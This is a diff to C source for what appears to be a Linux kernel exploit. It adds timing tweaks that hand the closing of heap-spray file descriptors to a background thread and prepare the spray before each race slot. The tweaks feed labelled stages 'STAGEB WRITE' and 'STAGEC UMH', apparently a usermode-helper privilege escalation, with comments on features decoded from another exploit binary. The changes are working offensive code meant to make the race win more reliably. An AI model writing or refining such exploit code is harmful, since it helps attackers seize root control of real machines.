@@ -1170,6 +1170,66 @@ static void full_close_fds_parallel(int *fds, unsigned int count)
 			"BC_OVERLAP_SWEEP slot=%u rc=0 flush=%u arm_failed=%d\n",
 			n, count, spawn_errno != 0 ? 1 : 0);
 }
+
+/* lhasa100 BC_OVERLAP full reorganisation: when the overlap knob is on,
+ * dispatch the spray batch close to a background thread so it overlaps the
+ * next slot's establishment instead of blocking the race path.  The previous
+ * pending close is joined first so at most one batch is outstanding; the
+ * slot loop calls full_close_fds_overlap_wait() before each race.  Inert
+ * unless BC_OVERLAP is set (then it closes in parallel/sequentially as
+ * before). */
+static pthread_t g_bc_overlap_close_tid;
+static int *g_bc_overlap_close_copy;
+static struct full_close_range_arg *g_bc_overlap_close_arg;
+static bool g_bc_overlap_close_pending;
+
+static void full_close_fds_overlap_wait(void)
+{
+	if (!g_bc_overlap_close_pending)
+		return;
+	pthread_join(g_bc_overlap_close_tid, NULL);
+	free(g_bc_overlap_close_arg);
+	free(g_bc_overlap_close_copy);
+	g_bc_overlap_close_arg = NULL;
+	g_bc_overlap_close_copy = NULL;
+	g_bc_overlap_close_pending = false;
+}
+
+static void full_close_fds_overlap(int *fds, unsigned int count)
+{
+	int *copy;
+	struct full_close_range_arg *arg;
+
+	if (count == 0)
+		return;
+	if (!g_bc_overlap) {
+		full_close_fds_parallel(fds, count);
+		return;
+	}
+	full_close_fds_overlap_wait();
+	copy = malloc(count * sizeof(*copy));
+	arg = malloc(sizeof(*arg));
+	if (copy == NULL || arg == NULL) {
+		free(copy);
+		free(arg);
+		full_close_fds_parallel(fds, count);
+		return;
+	}
+	memcpy(copy, fds, count * sizeof(*copy));
+	arg->fds = copy;
+	arg->begin = 0;
+	arg->end = count;
+	if (pthread_create(&g_bc_overlap_close_tid, NULL,
+			   full_close_range_worker, arg) != 0) {
+		free(arg);
+		free(copy);
+		full_close_fds_parallel(fds, count);
+		return;
+	}
+	g_bc_overlap_close_copy = copy;
+	g_bc_overlap_close_arg = arg;
+	g_bc_overlap_close_pending = true;
+}
 /* FD_WD_DRAIN: dispose a retired spray batch.  When FD_RETIRED_TO_KEEPER
  * is on the batch is handed to the keeper sockets (kept alive, avoiding the
  * RCU close flood); otherwise it is closed (in parallel when
@@ -1213,10 +1273,11 @@ static void spray_close_all(void)
 	unsigned int i;
 
 	if (spray_fds_live) {
-		/* lhasa100 FAST_CLOSE_THREADS/BC_CLOSE_PAR: close the whole
-		 * spray batch across threads when enabled; sequential
-		 * otherwise (default unchanged). */
-		full_close_fds_parallel(spray_fds, SPRAY_TOTAL);
+		/* lhasa100 BC_OVERLAP: dispatch the spray batch close to a
+		 * background thread when the overlap knob is on so it overlaps
+		 * the next slot's establishment; otherwise close in parallel /
+		 * sequentially as before (default unchanged). */
+		full_close_fds_overlap(spray_fds, SPRAY_TOTAL);
 		for (i = 0; i < SPRAY_TOTAL; i++)
 			spray_fds[i] = -1;
 		spray_fds_live = false;
@@ -2261,6 +2322,24 @@ static int full_flush_sweep(void)
  * the Stage B/C race so the first slot does not pay the establish cost.
  * Inert unless BC_PREBUILD_GUARDS is set; ensure_flush_pool is idempotent.
  * Decoded from lhasa100 BC_PREBUILD fn 0x30398 (DONE/CANCEL/FAIL logs). */
+/* lhasa100 BC_CPREP_EARLY: perform the slot's spray/control preparation
+ * before the race so the race's control write does not pay the setup cost.
+ * Inert unless BC_CPREP_EARLY is set.  When the spray batch is not live the
+ * early prep re-establishes it; on failure the legacy in-race preparation
+ * retries (the race path prepares as usual). */
+static void full_bc_cprep_early(unsigned int slot, const int *reclaim_cpus)
+{
+	if (!g_bc_cprep_early)
+		return;
+	if (!spray_fds_live && spray_prepare(reclaim_cpus) != 0) {
+		fprintf(stderr,
+			"BC_CPREP_EARLY fail slot=%u rc=%d; legacy prep will retry\n",
+			slot, errno);
+		return;
+	}
+	fprintf(stderr, "BC_CPREP_EARLY ok slot=%u\n", slot);
+}
+
 /* Upper bound for one BC_PREBUILD_GUARDS pool establishment.  The
  * prebuild is abandoned (flush pool returned) if it runs past this budget
  * or the run stops; the default is generous so a healthy establishment
@@ -4429,6 +4508,12 @@ int main(int argc, char **argv)
 				for (slot = 0; slot < 11U && !done_b; slot++) {
 					struct full_exploit_stage stage;
 
+					/* lhasa100 BC_OVERLAP: let the previous
+					 * slot's background spray close finish
+					 * before this slot's race (inert unless
+					 * BC_OVERLAP is set). */
+					full_close_fds_overlap_wait();
+					full_bc_cprep_early(slot, reclaim_cpus);
 					fprintf(stderr, "=== STAGEB WRITE slot=%u ===\n", slot);
 					done_b = full_run_cmsg_stage(&stage, slot, &base_config,
 								     filter, cpus[0], cpus[1],
@@ -4506,6 +4591,12 @@ stage_b_done:;
 					struct full_exploit_stage stage;
 					int marker_seen = 0;
 
+					/* lhasa100 BC_OVERLAP: let the previous
+					 * slot's background spray close finish
+					 * before this slot's race (inert unless
+					 * BC_OVERLAP is set). */
+					full_close_fds_overlap_wait();
+					full_bc_cprep_early(slot, reclaim_cpus);
 					fprintf(stderr, "=== STAGEC UMH slot=%u ===\n", slot);
 					done_c = full_run_cmsg_stage(&stage, slot, &base_config,
 								     filter, cpus[0], cpus[1],
